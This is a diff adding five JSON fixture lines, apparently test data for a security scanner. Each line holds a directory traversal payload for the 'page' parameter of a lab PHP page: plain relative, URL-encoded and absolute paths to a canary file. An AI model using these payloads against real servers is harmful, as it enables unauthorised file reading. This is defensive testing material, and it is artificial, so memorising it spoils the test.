@@ -1,0 +1,5 @@
+{"path": "/directory_traversal_1.php", "method": "GET", "location": "query", "param": "page", "raw": "../../../gt-canary/secret.txt", "decoded": "../../../gt-canary/secret.txt", "family": "relative"}
+{"path": "/directory_traversal_1.php", "method": "GET", "location": "query", "param": "page", "raw": "../../../../../gt-canary/secret.txt", "decoded": "../../../../../gt-canary/secret.txt", "family": "relative"}
+{"path": "/directory_traversal_1.php", "method": "GET", "location": "query", "param": "page", "raw": "..%2f..%2f..%2fgt-canary%2fsecret.txt", "decoded": "../../../gt-canary/secret.txt", "value": "../../../gt-canary/secret.txt", "family": "encoded"}
+{"path": "/directory_traversal_1.php", "method": "GET", "location": "query", "param": "page", "raw": "%2e%2e%2f%2e%2e%2f%2e%2e%2fgt-canary%2fsecret.txt", "decoded": "../../../gt-canary/secret.txt", "value": "../../../gt-canary/secret.txt", "family": "encoded"}
+{"path": "/directory_traversal_1.php", "method": "GET", "location": "query", "param": "page", "raw": "/gt-canary/secret.txt", "decoded": "/gt-canary/secret.txt", "family": "absolute"}
